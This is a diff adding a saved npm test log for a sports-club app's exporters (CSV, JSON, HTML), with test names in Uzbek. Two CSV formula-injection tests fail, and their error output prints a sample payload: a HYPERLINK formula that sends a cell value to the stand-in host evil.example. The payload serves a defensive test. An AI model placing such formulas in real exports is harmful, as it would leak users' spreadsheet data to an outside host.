@@ -1,0 +1,77 @@
+
+> sport-klub@0.1.0 test
+> npm test -w @sportklub/web && npm test -w @sportklub/api
+
+
+> @sportklub/web@0.1.0 test
+> tsx --test test/exporters.test.ts
+
+▶ Factory Method: ExporterFactory
+  ✔ format bo‘yicha to‘g‘ri sinf yaratiladi (1.1715ms)
+  ✔ CSV: BOM, ";" ajratkich, maxsus belgilar qo‘shtirnoqda (0.2178ms)
+  ✔ JSON: ustun nomlari kalit bo‘ladi, bo‘sh katak null (0.9521ms)
+  ✔ HTML: sarlavha, yozuvlar soni va XSS himoyasi (0.6867ms)
+  ✔ yangi format ro‘yxatga olinadi — mijoz kodi o‘zgarmaydi (0.2011ms)
+✔ Factory Method: ExporterFactory (5.5036ms)
+▶ Xavfsizlik: CSV formula in’eksiyasi
+  ✖ «=» bilan boshlangan matn formula sifatida bajarilmaydi (0.9771ms)
+  ✖ «+» va «@» bilan boshlangan matn ham himoyalanadi, sonlar o‘zgarmaydi (0.2972ms)
+✖ Xavfsizlik: CSV formula in’eksiyasi (1.5551ms)
+ℹ tests 7
+ℹ suites 2
+ℹ pass 5
+ℹ fail 2
+ℹ cancelled 0
+ℹ skipped 0
+ℹ todo 0
+ℹ duration_ms 278.7546
+
+✖ failing tests:
+
+test at test\exporters.test.ts:51:3
+✖ «=» bilan boshlangan matn formula sifatida bajarilmaydi (0.9771ms)
+  AssertionError [ERR_ASSERTION]: "=HYPERLINK(""http://evil.example/?d=""&B2;""Batafsil"")";+998 90 111 22 33;-350000;@SUM(1+1)
+      at TestContext.<anonymous> (D:\Desktop\for Coding\raw_projects\sport-klub\apps\web\test\exporters.test.ts:52:12)
+      at Test.runInAsyncScope (node:async_hooks:227:14)
+      at Test.run (node:internal/test_runner/test:1306:25)
+      at Test.start (node:internal/test_runner/test:1177:17)
+      at node:internal/test_runner/test:1769:71
+      at node:internal/per_context/primordials:466:82
+      at new Promise (<anonymous>)
+      at new SafePromise (node:internal/per_context/primordials:435:3)
+      at node:internal/per_context/primordials:466:9
+      at Array.map (<anonymous>) {
+    generatedMessage: false,
+    code: 'ERR_ASSERTION',
+    actual: false,
+    expected: true,
+    operator: '==',
+    diff: 'simple'
+  }
+
+test at test\exporters.test.ts:54:3
+✖ «+» va «@» bilan boshlangan matn ham himoyalanadi, sonlar o‘zgarmaydi (0.2972ms)
+  AssertionError [ERR_ASSERTION]: "=HYPERLINK(""http://evil.example/?d=""&B2;""Batafsil"")";+998 90 111 22 33;-350000;@SUM(1+1)
+      at TestContext.<anonymous> (D:\Desktop\for Coding\raw_projects\sport-klub\apps\web\test\exporters.test.ts:55:12)
+      at Test.runInAsyncScope (node:async_hooks:227:14)
+      at Test.run (node:internal/test_runner/test:1306:25)
+      at Suite.processPendingSubtests (node:internal/test_runner/test:897:18)
+      at Test.postRun (node:internal/test_runner/test:1447:19)
+      at Test.run (node:internal/test_runner/test:1372:12)
+      at async Promise.all (index 0)
+      at async Suite.run (node:internal/test_runner/test:1771:7)
+      at async Test.processPendingSubtests (node:internal/test_runner/test:897:7) {
+    generatedMessage: false,
+    code: 'ERR_ASSERTION',
+    actual: false,
+    expected: true,
+    operator: '==',
+    diff: 'simple'
+  }
+npm error Lifecycle script `test` failed with error:
+npm error code 1
+npm error path D:\Desktop\for Coding\raw_projects\sport-klub\apps\web
+npm error workspace @sportklub/web@0.1.0
+npm error location D:\Desktop\for Coding\raw_projects\sport-klub\apps\web
+npm error command failed
+npm error command C:\WINDOWS\system32\cmd.exe /d /s /c tsx --test test/exporters.test.ts
